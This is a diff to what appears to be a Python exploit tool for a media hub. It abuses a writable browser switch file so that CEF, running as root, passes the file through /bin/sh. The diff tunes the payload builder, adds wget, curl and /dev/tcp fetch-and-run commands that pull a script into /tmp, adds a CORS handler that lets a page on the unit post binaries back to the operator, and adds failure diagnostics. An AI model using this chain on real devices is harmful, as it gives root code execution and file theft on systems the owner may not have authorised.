@@ -3,8 +3,9 @@
 The hub's CEF app runs as root with --no-sandbox, and the CLI's own
 ``devtools set-cmdline-switch`` writes an arbitrary string to
 ``/usr/dolby/data/poweruser/flag_devtools``. That file is read twice: the GUI
-splits it on whitespace and keeps the tokens that are whitelisted switches, and
-CEF then runs it through ``/bin/sh`` because
+splits it on whitespace - quotes hold a value together and are taken off -
+and applies every switch it finds, with no test of the name. CEF then runs it
+through ``/bin/sh`` because
 ``--browser-subprocess-path`` points at it and ``--renderer-cmd-prefix`` is
 ``/bin/sh``. Semicolons separate shell commands, so the same bytes are both a
 switch list and a root shell script.
@@ -54,6 +55,18 @@ SWITCH_LIMIT = 600
 # command line. `Browser.getBrowserCommandLine` refuses without it. It is not
 # a payload hook, it executes nothing, and it leaves nothing behind.
 AUTOMATION = "--enable-automation"
+# What makes a `file://` page able to read the rest of the unit, which is how
+# a binary comes off a hub with no root. Not in the payload: it widens the
+# browser and buys the payload nothing.
+FILE_ACCESS = "--allow-file-access-from-files"
+# The one switch wal-e looks for before it reads the file at all.
+CDP_SWITCH = "remote-debugging-port"
+# What to write to empty the switch file. NOT "": epsh puts the word
+# `<string>` in the file when given an empty argument (measured), so the file
+# is not cleared and the next diagnosis reports that as the unit's switches.
+# A space is a real argument with nothing in it, and a file holding one is
+# ignored outright - wal-e never parses a file without CDP_SWITCH in it.
+CLEAR = " "
 
 SCRIPT_PATH = "/tmp/.r"
 # Where the download's own complaint lands. Six characters of redirection buy
@@ -83,14 +96,20 @@ SHELL_RAN = "s"
 # body, no status line, no headers - so `cat` gets the script and nothing else.
 # It runs in a subshell because a failed `exec` redirection kills a
 # non-interactive shell, and this shell still has to exec the browser.
+# `-T3`: a download in the switch file runs INSIDE a renderer the browser is
+# waiting for, and the launcher gives up on an app that has not loaded in
+# about fifteen seconds (measured on K0005169: `App status: FAIL_INTERNAL`
+# then a reload, every 15s). busybox wget's own network timeout is 900
+# seconds, so one dropped SYN would hold that renderer until the launcher
+# killed it - and the whole chain with it.
 FETCHERS = {
-    "busybox": "busybox wget -qO%(out)s %(url)s",
+    "busybox": "busybox wget -T3 -qO%(out)s %(url)s",
     # The same two by absolute path, for a firmware whose PATH does not reach
     # them. Measured on K0008009: busybox is /bin/busybox with no
     # /usr/bin/busybox, wget is /usr/bin/wget, and there is no curl at all.
-    "bbpath": "/bin/busybox wget -qO%(out)s %(url)s",
-    "wget": "http_proxy= wget -qO%(out)s %(url)s",
-    "wgetpath": "http_proxy= /usr/bin/wget -qO%(out)s %(url)s",
+    "bbpath": "/bin/busybox wget -T3 -qO%(out)s %(url)s",
+    "wget": "http_proxy= wget -T3 -qO%(out)s %(url)s",
+    "wgetpath": "http_proxy= /usr/bin/wget -T3 -qO%(out)s %(url)s",
     "shell": ("(exec 3<>/dev/tcp/%(host)s/%(port)d;echo GET %(path)s>&3"
               ";cat<&3)>%(out)s"),
     "curl": "curl -sko%(out)s %(url)s",
@@ -273,6 +292,12 @@ def payload(server, port, cdp_port=9222, gui=BROWSER_BINARY, flag_path=FLAG_PATH
         switches.insert(0, "--remote-debugging-port=%d %s"
                         % (cdp_port, AUTOMATION))
     out = "%s ;%s;" % (" ".join(switches), script)
+    if CDP_SWITCH not in out:
+        # Measured in wal-e itself: it reads the switch file, joins its lines,
+        # and looks for this string. Without it the file is never parsed at
+        # all, so a payload that leaves it out is a payload that cannot run.
+        raise ValueError("a switch file with no %s in it is never read by the "
+                         "hub, so this payload could not run" % CDP_SWITCH)
     if len(out) > SWITCH_LIMIT:
         raise ValueError(
             "the payload is %d characters, past the %d this allows. Put it in "
@@ -462,11 +487,11 @@ def browser_command_line(host, cdp_port=9222, timeout=8.0):
     """What the hub's browser says it was started with, or None.
 
     The one question nothing else answers: the debugging port being open
-    proves `--remote-debugging-port` was applied, and nothing more. wal-e
-    parses the custom switches itself and has a whitelist - "Unsupported id
-    for remote-debugging-port" is one of its own strings - so a firmware that
-    keeps that one and drops `--renderer-cmd-prefix` looks exactly like a
-    firmware that keeps both.
+    proves wal-e read the switch file - it looks for that switch name before
+    it parses anything - and that the port reached CEF. It says nothing about
+    the rest. Read out of the binary: there is no whitelist, every switch in
+    the file is applied, and the only name treated specially is
+    `remote-debugging-port` itself.
 
     Read-only, over the debugging port that is already open.
     """
@@ -645,24 +670,26 @@ def why_nothing_came_back(where, port, hub_answers=None, software=None, stages=(
         return [
             "the hub fetched the script, so the payload DID run and the network "
             "is fine - but none of the script's own marks came back.",
-            "that means the script started and stopped early. The first thing it "
-            "does is `busybox wget`, so a firmware without busybox would look "
-            "exactly like this.",
-            "`diagnose` records what the unit has; send that file.",
+            "that means the script started and stopped early. Every download "
+            "in it goes through one program or another, so a firmware with "
+            "none of them looks exactly like this.",
+            "`probe --only plain` lists what that unit could download with, "
+            "and reads its trace file; send that report.",
         ]
     if drew and not stages:
         out = ["the hub fetched the page this tool lent it %d time(s), so it can "
                "reach this computer and tcp/%d is not the problem." % (drew, port)]
         if "js" in rendered:
             out += [
-                "JavaScript from that page RAN on the hub, so a renderer exists "
-                "and our command prefix is not reaching it. This firmware's "
-                "browser is dropping `--renderer-cmd-prefix`: it keeps the "
-                "debugging port, which is why tcp/9222 is open, and that is not "
-                "the same thing.",
-                "nothing more can be done through the renderer on this unit. "
-                "Send a `diagnose` file - it now asks the browser for its own "
-                "command line, which says which switches survived.",
+                "JavaScript from that page RAN on the hub, so a renderer "
+                "exists. Two things do that, and they need opposite work:",
+                "  1. our shell ran, could not download, and handed the "
+                "process back - the prefix works and the transport does not",
+                "  2. this firmware never applied the prefix, and that is an "
+                "ordinary renderer",
+                "the trace file in /tmp tells them apart, and the browser's "
+                "own command line says which switches survived. Both are read "
+                "a few lines further down this run.",
             ]
         elif "page" in rendered:
             out += [
@@ -672,9 +699,10 @@ def why_nothing_came_back(where, port, hub_answers=None, software=None, stages=(
         else:
             out += [
                 "but nothing in that page ever came back - no image, no "
-                "JavaScript - so nothing is actually rendering it. The fetch is "
-                "the hub checking the address is reachable before handing it to "
-                "its browser, not the browser drawing it.",
+                "JavaScript - so the browser asked for it and nothing ever "
+                "parsed it. That is what a browser whose renderers die looks "
+                "like: the fetch is made by the browser process, and the "
+                "parsing needs a renderer.",
             ]
         if cmdline:
             out.append("the browser says it was started with: %s" % cmdline[:400])
@@ -723,7 +751,7 @@ class _Handler(BaseHTTPRequestHandler):
     def ctl(self):
         return self.server.ctl
 
-    def _send(self, body, ctype="text/plain", code=200):
+    def _send(self, body, ctype="text/plain", code=200, cors=True):
         if isinstance(body, str):
             body = body.encode()
         self.send_response(code)
@@ -819,6 +847,20 @@ class _Handler(BaseHTTPRequestHandler):
             self.ctl.note("%s uploaded %s (%s)" % (peer, name, util.human(len(body))))
             self.ctl.uploads[name] = dest
         self._send("ok")
+
+    def do_OPTIONS(self):
+        """Answer a preflight, so a page on the unit can post us a file.
+
+        A `file://` page posting a binary here is cross-origin. A post with no
+        content type needs no preflight, but a browser that sends one anyway
+        would have it refused, and the file with it.
+        """
+        self.send_response(200)
+        self.send_header("Access-Control-Allow-Origin", "*")
+        self.send_header("Access-Control-Allow-Methods", "POST, GET, OPTIONS")
+        self.send_header("Access-Control-Allow-Headers", "*")
+        self.send_header("Content-Length", "0")
+        self.end_headers()
 
 
 class _Server(ThreadingHTTPServer):
@@ -1045,8 +1087,10 @@ class Control:
             "page": "the hub's browser PARSED our page, so it really is "
                     "rendering it and not just checking the address",
             "js": "JavaScript RAN in the hub's browser, so a renderer exists. "
-                  "The payload is a renderer command prefix, so if it has not "
-                  "run, this firmware is not applying that switch",
+                  "That alone does not say whether it got there through our "
+                  "shell: with the prefix applied it could not have got there "
+                  "any other way, and with the prefix ignored it never touched "
+                  "it. The trace file in /tmp is what tells those apart",
         }
         stage = path.strip("/").split("/")[-1]
         with self._lock:
